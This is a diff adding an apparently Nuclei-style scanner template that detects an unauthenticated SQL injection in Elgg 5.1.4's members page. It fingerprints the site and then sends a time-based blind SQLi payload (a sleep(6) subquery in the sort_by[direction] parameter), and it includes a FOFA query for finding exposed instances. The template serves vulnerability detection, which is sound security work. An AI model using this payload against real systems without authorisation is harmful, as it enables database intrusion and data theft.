@@ -1,0 +1,51 @@
+id: elgg-sqli
+
+info:
+  name: Elgg 5.1.4 - SQL Injection
+  author: s4e-io
+  severity: high
+  description: |
+    Elgg 5.1.4 version has a SQL Injection vulnerability in the sort_by[direction] parameter. This vulnerability allows an unauthenticated attacker to manipulate SQL queries by injecting malicious SQL code, potentially leading to unauthorized data access or database compromise. No user authentication is required to exploit this vulnerability.
+  reference:
+    - https://github.com/4rdr/proofs/blob/main/info/Elgg_unauth_SQLi_5.1.4.md
+    - https://github.com/Elgg/Elgg
+  classification:
+    cwe-id: CWE-89
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: elgg
+    product: elgg
+    fofa-query: icon_hash="413602919"
+  tags: elgg,sqli,vuln
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(body,"elgg.js")'
+          - 'status_code == 200'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        @timeout: 20s
+        GET /members?sort_by%5Bproperty%5D=name&sort_by%5Bproperty_type%5D=metadata&sort_by%5Bdirection%5D=desc%2c(select*from(select(sleep(6)))a) HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'duration >= 6'
+          - 'contains(body,"All members")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4a0a00473045022065948f3deab09fa64cbe67976a8902b14a659eb2bd72f3cd671beae05b34b712022100ff27a52ee583a02ed3a17756182093e3507435935bd6529aa0f58e1b70158ed4:922c64590222798bb761d5b6d8e72950
